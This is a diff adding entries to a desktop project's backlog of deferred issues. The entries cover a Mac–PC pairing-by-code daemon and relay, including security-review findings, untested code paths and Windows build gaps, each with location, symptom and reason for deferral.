+  - Symptom: (1) the code's three words and the three-word check's words come from the same 1,296-word list (`coagent-crypto` `words.rs`): the owner sees three words twice for two different things, so the screens should name them differently ("code" and "check words"). (2) Anyone on the home network who can reach the relay's port can make a link fail, and anyone who saw the code can race the PC to the mailbox and take its place (the PC's `join_code` is then refused "code refused by the relay (used, expired or unknown)"): the screens must treat "linked on the Mac only" as a failure and say, for example, "if linking fails twice, make a new code; if it keeps failing, something on your network may be interfering". (3) `WINDOWS_NO_HOST_TEXT`, answered to `invite_code` on Windows without an outside relay as to `invite`, ends "or join with the other side's line"; a words lane may add "or code" (kept so no base reply changes)
+  - Why deferred: screen words belong to the wizard-text and app lanes (the coordinator's ruling in the PAIR-CODE brief)
+  - Discovered: 2026-12-06 during PAIR-CODE (drafting)
+- [ ] A learned relay pin is not compared with a contact's stored pin on a re-link by code ("relay identity changed")
+  - Where: `crates/coagent-daemon/src/engine.rs` `cmd_join_code` (the learned pin goes into the pending pairing) and the contact store written after the welcome
+  - Symptom: a re-link by code to a contact already known stores the new pin without saying it differs from the stored one; the PAKE still proves the pin to the two daemons, so a different pin means the convener now uses a relay with another certificate (a new identity or another relay), which the owner is not told
+  - Why deferred: not in this lane (the PAIR-CODE brief's "NOT in this lane" list)
+  - Discovered: 2026-12-06 during PAIR-CODE
+- Correction (PAIR-CODE, 2026-12-06): in the entry above beginning "The IPC request `shutdown` (lane DAEMON-SERVICE) has not been run on Windows", "Any same-user program can send it" holds on the Mac (a process of the same uid, the Unix socket's peer check); on Windows the pipe admits only the daemon's own logon session of the same user (`crates/coagent-ipc/src/windows.rs`: a DACL for the logon SID, then a check of the caller's user SID; written and type-checked, never run). `docs/DAEMON.md` §3's `shutdown` row now says both, and that a final save is attempted (on a failing disk it fails, as on SIGTERM, and the stop still happens) instead of "the state is saved".
+- [ ] The PC stop by `shutdown` is type-checked and not yet run (commit 33b6c12's message says "stop it cleanly on both systems"; a commit message cannot be changed)
+  - Where: commit `33b6c12` (lane DAEMON-SERVICE), lines 3-4 of its message
+  - Symptom: on Windows the `shutdown` request has been type-checked (`cargo xwin check`) and never run; the message's "on both systems" claims more than that
+  - Why deferred: needs the PC run of the entry above
+  - Discovered: 2026-12-06 by the DAEMON-SERVICE check (Minor 2), recorded during PAIR-CODE
+- Correction (PAIR-CODE ADDENDUM-4, 2026-12-07): in the entry above beginning "For the wizard-text and app lanes: three things the screens must say about pairing by code", the example words "if linking fails twice, make a new code" are WITHDRAWN (the coordinator's ruling): they invite a retry that gives whoever answers the PC at a wrong address one more guess. The screens say instead: a code that fails is dead; make a new one on the Mac. The PC's `join_code` now refuses such a code itself ("this code is dead: a pairing with it already failed; make a new code on the Mac").
+- [ ] A dead code is remembered in memory only: a restart of the PC's daemon within the code's life forgets it, and the code then admits one more guess at whoever answers the PC
+  - Where: `crates/coagent-daemon/src/engine.rs` (`dead_codes`); a kept form would touch `crates/coagent-daemon/src/store.rs` (every state file is read with unknown fields refused)
+  - Symptom: `join_code` with a code whose pairing ran and failed, the daemon restarted, the same code again within 600 s: it runs
+  - Why deferred: the daemon keeps no state file that can hold it without a new storage form; the coordinator's question STOP Q10 of lane PAIR-CODE
+  - Discovered: 2026-12-07 during PAIR-CODE ADDENDUM-4
+- [ ] Trust-read M-1: the Mac can show a code link as done while the PC failed ("linked on the Mac only"), caused by a party on the PC's path that cuts the PC after its confirm and holds no key
+  - Where: `crates/coagent-daemon/src/engine.rs` (`on_paired`, `convener_setup`: the convener's state until the joiner's first session frame), `docs/DAEMON.md` §3 `status`, and the app's screens
+  - Symptom: the convener's `status` shows `pairing: done`, a session and a stored contact `by_code_with_me` while the joiner answered "pairing failed" (the read's probe P-6)
+  - Why deferred: named for the backlog by the owner's ruling of 2026-12-07 (card trust-read-broken, option a); not built in that round
+  - Discovered: 2026-12-07 by the trust read of lane PAIR-CODE
+- [ ] Trust-read M-2: the joiner's hello and the inviter's Noise static key are readable before the words are proven
+  - Where: `crates/coagent-crypto/src/pairing.rs` and `crates/coagent-proto/src/handshake.rs` (the Noise pattern and where the hello rides): a change of the pairing messages on the wire
+  - Symptom: whoever answers in the mailbox reads the PC's hello (device keys, display name, client, adapters) from message 2, and the Mac's static key from message 3, without the code (probes P-2a, P-2b, P-8)
+  - Why deferred: as M-1
+  - Discovered: 2026-12-07 by the trust read of lane PAIR-CODE
+- [ ] Trust-read M-3: a host that reaches the relay can take nameplates (1 to 9,999) and so block every code link
+  - Where: the relay server (`crates/coagent-relay/src/limits.rs`, `state.rs`, `meter.rs`: joins by nameplate per address, the nameplate range) or a longer nameplate (`crates/coagent-crypto/src/pake.rs`)
+  - Symptom: a taken code is refused on the PC "code refused by the relay …" and the Mac shows `waiting` and refuses a new `invite_code` until `end` or 600 s (probe P-5); repeatable for every code
+  - Why deferred: as M-1
+  - Discovered: 2026-12-07 by the trust read of lane PAIR-CODE
+- [ ] Trust-read m-1: a failed guess is not shown to both owners as a wrong code
+  - Where: `crates/coagent-daemon/src/engine.rs` (the convener's failure texts for a joiner-seat failure) and the app's screens
+  - Symptom: a guess in the Mac's joiner seat shows on the Mac as `waiting`, then "the other side left the mailbox" or "timed out"; a guess at a wrong address never shows on the Mac (probes P-5, P-8)
+  - Why deferred: as M-1
+  - Discovered: 2026-12-07 by the trust read of lane PAIR-CODE
+- [ ] Trust-read n-1: `spake2` 0.4 accepts the identity point and a small-order element as the peer's message
+  - Where: `crates/coagent-crypto/src/pake.rs` (refuse such a message before `finish`)
+  - Symptom: the inviter goes on to Noise message 1 after such a message (probe P-3b); no gain for an attacker was found
+  - Why deferred: as M-1
+  - Discovered: 2026-12-07 by the trust read of lane PAIR-CODE
+- [ ] Trust-read n-2: `join_code` blocks the daemon's engine for up to 10 s (the learning connect)
+  - Where: `crates/coagent-daemon/src/engine.rs` `cmd_join_code` and `crates/coagent-daemon/src/link.rs` `mailbox_join_nameplate` (connect off the engine loop)
+  - Symptom: a `status` sent 2 s into a `join_code` to a silent address is answered at 10 s (probe P-7)
+  - Why deferred: as M-1
+  - Discovered: 2026-12-07 by the trust read of lane PAIR-CODE
+- [ ] Trust-read n-3: `end` answers `{"ended": false}` when it cancelled a waiting code invitation
+  - Where: `crates/coagent-daemon/src/engine.rs` (the `end` command) and `docs/DAEMON.md` §3 `end` row
+  - Symptom: the owner may think nothing happened, while the waiting pairing was ended and its mailbox burned (probe P-5)
+  - Why deferred: as M-1
+  - Discovered: 2026-12-07 by the trust read of lane PAIR-CODE
+- [ ] cargo warns "unused workspace dependency `rand_core`" on every build of the workspace
+  - Where: root `Cargo.toml:38` (`[workspace.dependencies]` `rand_core`)
+  - Symptom: `warning: unused workspace dependency \`rand_core\`` on `cargo check`/`clippy`/`test`; seen 2026-12-07 on the base copy of `33b6c12` as well (cargo 1.100.0), so not caused by lane PAIR-CODE; not seen in that lane's logs of 2026-12-06
+  - Why deferred: `Cargo.toml` is forbidden to lane PAIR-CODE; harmless (a warning, exit 0)
+  - Discovered: 2026-12-07 during PAIR-CODE ADDENDUM-4
+- [ ] A dead-code record that survives a restart of the joining daemon (option (b) of lane PAIR-CODE's question Q10; the coordinator ruled memory only for that round, the owner decides when (b) is built)
+  - Where: a new data-folder file, e.g. `dead-codes.json` (nameplates and wall-clock ends only, nothing from the words), written atomically through `crates/coagent-daemon/src/datadir.rs` like the others and quarantined (never deleted) if unreadable; this needs `crates/coagent-daemon/src/store.rs` (or a second writer in `engine.rs` beside the store)
+  - Symptom: today a restart of the joining daemon while a code is live forgets that the code failed, and the code admits one more guess per restart (`tests/pc_code.rs` `pc_dead_code_known_residual_restart_forgets`, which a fix turns red on purpose)
+  - Costs: the data folder's documented layout (`docs/DAEMON.md` §5); the tests that list a data folder's files (`pc_code_never_on_disk_or_in_a_log`, the differential's file comparison, which would show the new file after a failed code only); a wall clock instead of the monotonic one (compared so that a clock set back keeps a record longer, never shorter). Not a field in `contacts.json`/`session.json`: those are read with unknown fields refused, so an older daemon would refuse to start on them
+  - Why deferred: the coordinator's ruling (ADDENDUM-5 of lane PAIR-CODE); the owner's card on the restart residual
+  - Discovered: 2026-12-07 during PAIR-CODE ADDENDUM-4/5
+- [ ] Sentences in two crates' comments that the trust read of lane PAIR-CODE found false (finding m-2); a ready correction is the patch `5_Project_History/PAIR_CODE_R2_forbidden-crate-comment-edits.patch` in the project folder (outside this repository; comment lines only), for the lane that owns those crates
+  - Where: `crates/coagent-crypto/src/pairing.rs:18-19` ("A wrong code therefore fails on BOTH sides: the joiner at msg3 (Noise), the inviter because no valid confirm can ever arrive"), `:20` ("The inviter sends its own confirm only after checking the joiner's", true but silent that the inviter reports success once IT has checked, so a cut can leave the joiner failed), `:25-26` ("a new attempt needs a new code (the relay burns the mailbox on `abort`)"); `crates/coagent-proto/src/handshake.rs:6-7` ("None of them carries the code, a key, or a secret: SPAKE2 and Noise handshake messages are public by construction")
+  - Symptom: "both sides" holds for both runs of one pairing, not both machines (a party at another relay playing the inviter involves only the joiner's run); the relay burns only its own mailbox, so a run that failed at another relay left the code usable until the daemon's dead-code refusal; Noise messages 2 and 3 carry each side's static key and hello, encrypted under keys a party without the code can derive
+  - Why deferred: those crates are outside lane PAIR-CODE (the coordinator's ruling Q12: no change there in that round)
+  - Discovered: 2026-12-07 by the trust read of lane PAIR-CODE (m-2, its table (b))
+- [ ] The dead-code reply's middle clause "a pairing with it already failed" is false in two cases (R2 check, note N-1)
+  - Where: `crates/coagent-daemon/src/engine.rs` `CODE_DEAD_TEXT` (the reply of `join_code`) and `docs/DAEMON.md` §3 `join_code` row
+  - Symptom: (1) a NEW code from the Mac that drew the same nameplate as a dead one, within 600 s of the dead one's pake message (about 1 in 9,999 per new code), is refused with that text although no pairing with it ran; (2) with 1,024 dead codes held, every code is refused with that text. The reply's last clause ("make a new code on the Mac") is right in both cases
+  - Why deferred: as ordered by the coordinator (ADDENDUM-4/8 of lane PAIR-CODE: `engine.rs` not changed in the round that found it); a later text could read "this code cannot be used here now; make a new code on the Mac"
+  - Discovered: 2026-12-07 by the R2 check of lane PAIR-CODE
+- [ ] The dead-code record's life is counted on the monotonic clock (R2 check, note N-5)
+  - Where: `crates/coagent-daemon/src/engine.rs` (`dead_codes`, `Instant`, `PAIRING_TIMEOUT`)
+  - Symptom: on a system where that clock stops while the machine sleeps (macOS), a record lasts longer than 600 s of wall time: the safe direction (a code stays refused longer, never shorter); a record kept across restarts (the option (b) entry above) would need a wall clock compared the same safe way
+  - Why deferred: harmless as built; named so the kept-record lane chooses its clock knowingly
+  - Discovered: 2026-12-07 by the R2 check of lane PAIR-CODE
+- Correction (PAIR-CODE ADDENDUM-9, 2026-12-07): the screen words in the correction entry above beginning "Correction (PAIR-CODE ADDENDUM-4, 2026-12-07)" ("a code that fails is dead; make a new one on the Mac") say more than the daemon does (R2 check, note N-2). The true form for the app lane: "A code whose pairing ran and failed is dead: make a new one on the Mac. A try that ended before the other side answered (nothing reached, or the code refused by the relay) may be repeated with the same code."
+- Correction (PAIR-RESTART, 2026-12-07): the entries above beginning "A dead code is remembered in memory only" and "A dead-code record that survives a restart of the joining daemon" are closed by commit `a6a9f0d` (lane PAIR-RESTART, the owner's ruling of 2026-12-07, option a "Land now, close it right after"). The PC's daemon now keeps each dead code's nameplate and the end of its refusal in `dead-codes.json` in its data folder (0600, written atomically through `DataDir::write_atomic`; nothing from the words), written when a peer's pake message arrives and before that message is handled (a failed write aborts that pairing there, so nothing more is sent), rewritten without that nameplate at a link, and read at every start; after a restart or a crash the same code is refused (`tests/pc_code.rs` `pc_dead_code_refused_after_a_restart`, `pc_dead_code_refused_after_a_crash`; the old test of the residual was renamed to the first and inverted). The kept form differs from the second entry's sketch in one point: a `dead-codes.json` that cannot be read or is not valid refuses the start (as `gate.json`), it is not quarantined (the owner's ruling of 2026-12-07: refuse to start and name the file) [Q-A]. The entry above beginning "The dead-code record's life is counted on the monotonic clock" is answered for the kept form: in memory the life stays on the monotonic clock; on disk the end is wall-clock Unix seconds, an end already passed at a start is dropped, and an end more than 600 s ahead (a clock set back, or an edited file) is held to 600 s from that start, never longer.
+- [ ] Two timing rules of the kept dead-code record are right at `981b3dd` but guarded by no test (the independent check of lane PAIR-RESTART, Minor findings M-1 and M-2; test additions owed, no product change): (1) the start gives a loaded entry only the time it has left, `crates/coagent-daemon/src/engine.rs:466` `(np, t0 + Duration::from_secs(left))`; the mutant `(np, t0 + PAIRING_TIMEOUT)` leaves the lib and `pc_code` tests green; owed: in `pc_dead_code_file_read_at_start`, one entry ending 2-3 s after the start, a wait past its end, and an assertion that the code runs (`code refused by the relay …`); (2) a write never extends an entry, `engine.rs:2514` `(*np, *until - t)`; the mutant `(*np, PAIRING_TIMEOUT)` leaves the lib and `pc_code` tests green; owed: load an entry with about 30 s left, make a mark for another code, assert the first entry's `until` is unchanged, and in `pc_dead_code_refused_after_a_failed_guess` assert the new row's `until` is within [mark+599, mark+601]. Both mutants only lengthen a refusal (the safe side).
+- [ ] relay lane / PACKAGING (SERVICES, RULING 7): a relay outlives a killed app and keeps LISTENING ON THE HOME NETWORK until the next app start
+  - Where: `apps/desktop/src-tauri/src/service/relay.rs` (`start`, `reap`); `coagent relay` in `crates/coagent-cli`
+  - Symptom: if the app is killed (Force Quit, a crash, SIGKILL) during a session, `coagent relay` keeps listening on the Mac's home-network address, port 7443, until the app starts again (`reap` stops it then: test `sv_relay_reaped`). A logout, restart or shutdown stops it (ADDENDUM-1, `Service::logout_stop`)
+  - Why deferred: the fix (the relay exits when its parent's pipe closes, e.g. an `--exit-on-stdin-eof` flag, or a guard like the daemon's `relay-guard`) is a change under `crates/`, which SERVICES may not touch
+  - Discovered: 2026-12-06 during SERVICES
+- [ ] SERVICES follow-up (RULING 8): the home address is `ipconfig getifaddr en0` only
+  - Where: `apps/desktop/src-tauri/src/service/relay.rs` (`ipconfig_en0`, `address_from`); `service/mod.rs` (`listen_addr`)
+  - Symptom: a Mac on Ethernet, a USB or Thunderbolt adapter, or with Wi-Fi on another interface number has no en0 address: Start session answers "This Mac has no home-network address on Wi-Fi (en0)". Choosing among interfaces is not done
+  - Why deferred: RULED (point 8): choosing among interfaces goes to BACKLOG
+  - Discovered: 2026-12-06 during SERVICES
+- [ ] SERVICES follow-up (RULING 8, case "the address changes while a session is on")
+  - Where: `apps/desktop/src-tauri/src/service/mod.rs` (`session_start`; no address watcher)
+  - Symptom: the relay keeps listening on the old address; the other computer cannot reach it; the state line still says "Session: on". The owner must End session and Start session again (a new address means a new url, so the other computer must join again)
+  - Why deferred: watching the address needs a periodic probe or a system notification and a re-link rule, which no ruling covers
+  - Discovered: 2026-12-06 during SERVICES
+- [ ] daemon lane (SERVICES, ADDENDUM-1 point 2): `status` cannot tell a session kept from before this start from a fresh one
+  - Where: `crates/coagent-daemon` (`status`'s `session` object); app: `service/mod.rs` (`classify`, `adopt`)
+  - Symptom: after a logout, the next start's daemon reports the kept session as `session.ended: false, connected: false, reconnects: 1` (test `sv_logout_is_not_quit`, printed). No field says "restored from disk". The app says `SessionLeftOpen` for ANY live session found at start, because at start nothing can have paired yet; a daemon adopted at start could in principle hold a session paired by another client since the app was killed
+  - Why deferred: a "restored" flag is a daemon change (`crates/`)
+  - Discovered: 2026-12-06 during SERVICES
+- [ ] daemon lane (SERVICES, T9 9b): a seal with nothing new is told from a failed filing only by its action TEXT
+  - Where: `crates/coagent-daemon/src/audit.rs` (`T_NOTHING_NEW`, row `10/14 (NothingToSeal)`); app: `service/session.rs` (`NOTHING_NEW`, `seal_answer`)
+  - Symptom: `audit_seal` answers `sealed: false` both for "nothing new since the last filed point" (nothing lost by ending) and for a filing that did not land (rows 7, 10/14 unwritten, unavailable). The app compares `action` with the daemon's exact sentence; a re-wording in the daemon would make every "nothing new" End stop before `end` (safe direction, but the owner would see "could not be filed")
+  - Why deferred: a machine-readable field (e.g. `nothing_new: true`) is a daemon change
+  - Discovered: 2026-12-06 during SERVICES
+- [ ] daemon lane (SERVICES): `end` on a session that is already ended answers `ended: true` again
+  - Where: `crates/coagent-daemon` (`end`); app: `ui/app.js` End texts, `service/mod.rs` (`session_end`)
+  - Symptom: after End session, the daemon keeps the ended session in `status` (`session.ended: true`); a second End answers `{"ended": true}` again (test `sv_session_order_against_real_daemons`, printed), so the page says the session ended a second time
+  - Why deferred: daemon behaviour; the page's texts are lane LINK-UI / WIZARD's
+  - Discovered: 2026-12-06 during SERVICES
+- Note (SERVICES, 2026-12-06), on APP-FIX item 4 above: the daemon the app now starts runs with `--idle-exit-secs never` on both systems (`service/daemon.rs` `mac_args`, `pc_args`), so the app's own `status` requests no longer postpone an idle exit of a daemon it started. A daemon started outside the app keeps its own setting.
+- [ ] SERVICES: cases written in code but not covered by a test
+  - Where: `apps/desktop/src-tauri/src/service/mod.rs`, `service/daemon.rs`, `src/tray.rs`, `src/commands.rs`
+  - Symptom: no test runs these (the code is reasoned only): 2b our daemon answering without its check or log (stopped); 2d another daemon winning the lock during a start; 2g no answer within 15 s (kept and watched); 3d an adopted daemon disappearing (three missed probes, then T3); 4b the one SIGTERM after a stop request with no exit; 4d/4e a bad or missing answer to the stop request; 7b the relay exiting by itself during a session (started again once); 8h a restarted daemon without its check or log; 9d's 10-minute second-End window inside `Service` against a daemon whose filing really fails (only `session::end_sequence` is unit-tested); 9f `end` failing; `Service::reload` and 1b's restart when the arguments changed; `ensure_dir`'s refusals (a link, another owner, group- or other-writable); the tray's state line, Start session, Quit's 30 s bound and the `cmd_*` wiring (no window may be opened in this lane)
+  - Why deferred: each needs a daemon made to misbehave (a fault-injection build or a stand-in program) or a window run; neither is in the SERVICES brief
+  - Discovered: 2026-12-06 during SERVICES
+- Note (SERVICES fix round, 2026-12-06), on the untested-cases entry above: 9d against a daemon whose filing really fails is NOW run (`sv_seal_mark_per_session`, a test-only socket relay fails chosen filings); 1b's restart on changed arguments no longer exists (a daemon not running exactly the app's arguments is never stopped, ADDENDUM-4). Still not run: the 10-minute bound running out; Quit's 30 s bound while another step holds the service's lock.
+- [ ] SERVICES: a daemon the app started under OLDER settings is left running after a restart of the app
+  - Where: `apps/desktop/src-tauri/src/service/mod.rs` (`Service::adoptable`, `not_ours`)
+  - Symptom: if the settings change while the app is not running (or the app is updated, which changes the bundled path), the daemon it started earlier runs other arguments than the app would give now. It is not adoptable (ADDENDUM-4), so it is never stopped; the state line says a CoAgent program is running that this app did not start or cannot vouch for, and Start session is refused until it is gone (a logout or restart ends it)
+  - Why deferred: nothing the app can observe tells that daemon from one another program of the same user started with a matching record (ruled: no stop then). A way out for the owner (e.g. a screen action "stop it", or the daemon reporting who started it) is a design/WIZARD question
+  - Discovered: 2026-12-06 during SERVICES fix round (ADDENDUM-4 point 2)
+- [ ] SERVICES: adoption reads the process's arguments as one space-joined text
+  - Where: `service/daemon.rs` `runs_exactly` (`/bin/ps -p <pid> -o args=`)
+  - Symptom: an argument holding a space and the same text split in two look alike. A different split is refused by the daemon's own parser (a stray word) unless a chosen setting itself holds text shaped like ` --flag value`; the gate and the audit log are checked separately from `status`, so an unprotected daemon cannot pass
+  - Why deferred: the argument vector itself needs `libc`/`sysctl(KERN_PROCARGS2)`, which this app does not use (no unsafe code, manifest not this lane's)
+  - Discovered: 2026-12-06 during SERVICES fix round (ADDENDUM-4 point 1)
+- [ ] SERVICES: a subnet's own broadcast or network address is accepted as the home-network address
+  - Where: `service/relay.rs` `address_from`
+  - Symptom: `192.168.1.255` or `10.0.0.0` from `ipconfig getifaddr en0` is accepted (no netmask in that text); only `255.255.255.255` is refused as broadcast. The README says so
+  - Why deferred: needs the netmask (`ipconfig getoption en0 subnet_mask` or similar), not read or rehearsed in this lane; en0 normally holds a host address
+  - Discovered: 2026-12-06 during SERVICES fix round (ADDENDUM-4 point 6)
+- [ ] PC (for PACKAGING's first PC work order, WO-P1): the SERVICES lane's Windows lines are UNRUN and NOT TYPE-CHECKED
+  - Where: `service/record.rs` (`#[cfg(windows)]` `FILE_FLAG_OPEN_REPARSE_POINT = 0x0020_0000` in `open_log`); `service/mod.rs` (`#[cfg(not(unix))]` branches of `adoptable` and `quit_timed_out`); `service/login.rs` (Run key)
+  - Symptom: the Windows check stops at `llvm-rc` on this Mac (brief FC-3); none of these lines has been compiled or run
+  - Why deferred: needs a Windows machine. Add to WO-P1's list: type-check; run `sv_no_write_through_links` (or its PC form: a link or junction at `service\app.log`, `coagentd.log`, `coagentd.log.1`, `daemon.json`, `relay.json` and the settings temp file) and show nothing is written through any of them; the adoption rows on the PC
+  - Discovered: 2026-12-06 during SERVICES fix round (ADDENDUM-4 point 4)
+- [ ] daemon lane (found by SERVICES fix round N14): a restored session reconnects 50-100 s after the relay returns from a one-minute outage
+  - Where: `crates/coagent-daemon` (the session link's reconnect back-off: "session link down (relay unreachable …); reconnecting")
+  - Symptom: Item 1 step 5, five runs (relay down ~61 s, the gated daemon restarted while it was down): both daemons showed `session.connected` 51.3, 91.1, 55.2, 77.1 and 96.4 s after the relay listened again (3 of 5 over 60 s). The owner's linking screen waits that long after Start session
+  - Why deferred: daemon behaviour; SERVICES may not change `crates/`. Suggested: cap the back-off (e.g. 10 s) or retry at once when the relay's port accepts again
+  - Discovered: 2026-12-06 during SERVICES fix round (ADDENDUM-3 N14); records under the lane's scratch `n14/`
+
+- [ ] SERVICES: a link at `<home>/Library/Application Support` is followed when the app makes `<CoAgent>`
+  - Where: `apps/desktop/src-tauri/src/service/daemon.rs` `ensure_dir` (absent branch: the parent is looked at with `fs::metadata`, which follows a link)
+  - Symptom: with `Application Support` a link to another folder of the owner's, the first start makes `CoAgent` inside that folder (the check's note c13). Every later write is then held to the folder rule from `<CoAgent>` down, but not above it.
+  - Why deferred: `Application Support` is the system's folder, above the app's own; refusing a link there would refuse setups the owner made on purpose, and that is a ruling, not a fix in this round.
+  - Discovered: 2026-12-06 during SERVICES fix round 2 (R2 verdict note c13)
+- [ ] SERVICES: the folder rule's "another user's folder" half is not run by a test
+  - Where: `apps/desktop/src-tauri/src/service/record.rs` `real_dir` (`m.uid() != own_uid()`)
+  - Symptom: none seen; `tests/sv_folder_rule.rs` uses a folder of the owner's that others may write to (refused by the same check) because a folder of another user cannot be made without that user or root.
+  - Why deferred: needs a second account or root, which this lane does not use.
+  - Discovered: 2026-12-06 during SERVICES fix round 2 (ADDENDUM-6 A2)
+- [ ] SERVICES: the window between the folder check and the write
+  - Where: every caller of `record::folders_ok` (the check, then the open by path)
+  - Symptom: a program already running as the owner can swap `service/` or `<CoAgent>` for a link between the check and the open; the open follows a link in a folder part of the path (`O_NOFOLLOW` covers only the last name). Closing it needs `openat` on a held folder handle, which std does not offer without `libc`.
+  - Why deferred: no `libc` and no new crate in this lane; such a program can already write the files itself.
+  - Discovered: 2026-12-06 during SERVICES fix round 2 (R-N2)
+- [ ] SERVICES: Start session 8h's last arm has no real-program test
+  - Where: `apps/desktop/src-tauri/src/service/mod.rs` `session_start` 8h, the `_` arm (`stop_ours` after a probe that did not read the held, checked daemon)
+  - Symptom: none seen. It is reached only if the daemon changes between `start_daemon`'s first answer and the next probe. It shares `stop_ours`, whose stop requests are counted at the socket on twelve rows of `tests/sv_one_stop_request.rs`.
+  - Why deferred: no way to make that change happen on demand with real programs in this round.
+  - Discovered: 2026-12-06 during SERVICES fix round 2 (ADDENDUM-6 A1)
+- [ ] PLUGIN-RENDER (found by SERVICES fix round 2): the add-on writer does not hold `<CoAgent>` to the folder rule
+  - Where: `apps/desktop/src-tauri/src/plugin/write.rs` `write_steps` (the staging folder is made in `plugin_dir.parent()`, i.e. `<CoAgent>`, and renamed to `plugin/`)
+  - Symptom: by reading only (not run): `<CoAgent>` itself is not looked at with `symlink_metadata` before the staging folder is made in it, so a link put in for `<CoAgent>` would be written through. SERVICES' writes now call `service::record::folders_ok` first (ADDENDUM-5 R-N2).
+  - Why deferred: `plugin/` is lane PLUGIN-RENDER's; SERVICES may not change it. Suggested: call `crate::service::record::folders_ok(parent, 0)` before the first write.
+  - Discovered: 2026-12-06 during SERVICES fix round 2 (R-N2 call-site list)
+- [ ] SERVICES: one shared "stop our relay by record" function
+  - Where: `apps/desktop/src-tauri/src/service/relay.rs` `reap` and `service/mod.rs` `quit_timed_out` (both: read `relay.json`, `is_ours`, SIGTERM, wait 5 s, SIGKILL, remove the record); the logout's busy branch differs on purpose (TERM only, no wait: the 10 s logout bound)
+  - Symptom: none; the same steps are written twice, so a later change to one may miss the other.
+  - Why deferred: out of SERVICES fix round 3 by ADDENDUM-8 (nothing built).
+  - Discovered: 2026-12-06 during SERVICES ADDENDUM-7 sweep (item 3)
+- [ ] SERVICES: the signal fallback after a stop request is not counted at the socket
+  - Where: `apps/desktop/src-tauri/src/service/mod.rs` `stop_ours`, the 4b branch (`daemon::signal(pid, "TERM")` when the stop request brought no exit)
+  - Symptom: none seen; a signal is not a request, so `StopFront` cannot count it, and 4b has no real-program row (it is reached in row m of `tests/sv_one_stop_request.rs` only against a daemon already dead).
+  - Why deferred: out of SERVICES fix round 3 by ADDENDUM-8.
+  - Discovered: 2026-12-06 during SERVICES ADDENDUM-7 sweep (item 5)
+- [ ] SERVICES: the folder window without a held folder handle, now including the relay's identity file
+  - Where: every path open under `<CoAgent>` after `record::folders_ok` (the entry above from fix round 2), and the relay child's own open of `<CoAgent>/relay/relay.id` by path after `Service::start_relay_at`'s checks
+  - Symptom: a folder swapped for a link between the check and the open is followed. Only a program already running as the owner can do it (the folders are the owner's and not writable by others).
+  - Why deferred: closing it needs `openat` on a held folder handle (no `libc` in this lane) or an identity handed to the relay some other way (`crates/`). Out of fix round 3 by ADDENDUM-8.
+  - Discovered: 2026-12-06 during SERVICES fix round 2 (R-N2); widened 2026-12-07, fix round 3 (R3-N4)
+- [ ] SERVICES: a daemon that reports another pid in its status answer is not caught
+  - Where: `apps/desktop/src-tauri/src/service/mod.rs` `Service::held` (trusts `status.pid`); the R3 check's note W-a2
+  - Symptom: by reading only: a program answering at the socket name with the held daemon's pid would be taken for it. It would need the app's pid and the socket name, and to answer the protocol.
+  - Why deferred: out of fix round 3 by ADDENDUM-8; telling a process from its answer needs the peer's credentials on the socket (`libc`/`getpeereid`) or a daemon change (`crates/`).
+  - Discovered: 2026-12-06 by the SERVICES R3 check (W-a2)
+- [x] SERVICES: Start session 8h's last arm has no real-program test (entry above): DONE in fix round 3, row m of `tests/sv_one_stop_request.rs` (the held daemon killed during the relay's start; 1 stop request counted; the doubled-stop mutant counts 2). Noted 2026-12-07.
+- [ ] SERVICES: a stranger met during a session leaves the app's relay listening
+  - Where: `apps/desktop/src-tauri/src/service/mod.rs` `Service::not_ours` (reached from the held daemon's periodic probe or any action's probe while `st.relay` is Some)
+  - Symptom: by reading (row wcs stops it by Quit and does not check it before): the line becomes `RunningOutsideUnchecked`, nothing is sent to the stranger, but the relay this app started keeps listening (the app's own daemon still runs, unreachable at its name) until Quit or the relay's own exit (End is refused over a stranger and stops nothing). Rows a6-rb stop the relay on the paths ADDENDUM-8 names; the periodic probe and the other paths do not.
+  - Why deferred: not in ADDENDUM-8's closed list; whether the session's relay should stop when its daemon is no longer reachable is for the coordinator.
+  - Discovered: 2026-12-07 during SERVICES fix round 3 (reading for row wcs)
+- [ ] SERVICES: a started daemon that stops answering but keeps running keeps its running-kind line until an action
+  - Where: `apps/desktop/src-tauri/src/service/mod.rs` `watch_held` with `adopted == false` (missed probes are not counted for a started daemon, whose death is its child's exit)
+  - Symptom: by reading: a silent but living started daemon (or its socket name removed with nothing in its place) leaves `Running`/`SessionOn` standing until the next action's probe sets `NoAnswer`/`Stopped`. A stranger IS met within one period (rows wc, wcs).
+  - Why deferred: ADDENDUM-8 item 2 (c) rules the stranger bound only; counting misses for a started daemon would also need a rule for what to do with it (no restart over a living child).
+  - Discovered: 2026-12-07 during SERVICES fix round 3
+- [ ] SERVICES: a daemon can be started over a holder of its name that does not answer
+  - Where: `apps/desktop/src-tauri/src/service/mod.rs` `start_daemon` (:768; it spawns at :785 with no probe before the spawn); Start session 8d-8g (`held_now` :694 gives `Held::Nothing` on a probe with no usable answer (:712), only `Held::Stranger` is refused (:1225), and 8g starts when the app holds no daemon (:1238-1242)); and the starts right after `stop_ours` returned `Ok` (8g :1238-1242, `session_end`'s restart :1465-1466, `reload` :1511-1512; `stop_ours` returns `Ok` with no probe when the app holds no daemon)
+  - Symptom: by reading: a second CoAgent program can be started while something holds its connection without answering (a holder that takes the name during the relay's start in Start session, or between the last probe and the start)
+  - Why deferred: closing it needs a probe inside `start_daemon` before every start, wider than fix round 6
+  - Discovered: 2026-12-07 during SERVICES fix round 6 (a reading of the start paths)
+- [ ] Windows: daemon test targets that do not build on Windows, as seen on the owner's PC (adds evidence to the open entry "Windows: the daemon's existing test files and the unit tests inside `src/` are not compiled for Windows", 2026-11-22)
+  - Where: crates/coagent-daemon/tests/common/mod.rs (`std::os::unix`, Unix modes), so each test file that holds `mod common;` (among them tests/dn_help.rs:11); the `#[cfg(test)] mod tests` of src/datadir.rs and src/store.rs
+  - Symptom: Friday's PC work order WO-G1 at 030241f (2026-12-07): `cargo clippy --locked -p coagent-daemon --all-targets -- -D warnings` exit 101, 44 errors (E0433 x17, E0599 x27), each in test code, none in product code; a Windows run must name its targets one by one (WO-G2 at fcfe303 did, and was green)
+  - Why deferred: those test files are outside lane PC-UNINSTALL-GUARD-2; a Windows test layer is its own lane
+  - Discovered: 2026-12-07 by Friday's WO-G1 results
+- Note (WIZARD, 2026-12-08; APP-FIX check, Note on the idle entry): the APP-FIX entry on `status` requests and the daemon's idle clock says the three-word check's once-a-second `status` "never postpones one". That is wider than the code: the check starts only in a live session, but its 120 s loop (`apps/desktop/ui/app.js` `verifyStart`) goes on asking if the session ends meanwhile, and those requests then postpone an idle exit. The README's idle bullet now says so; the older entry is left as written.
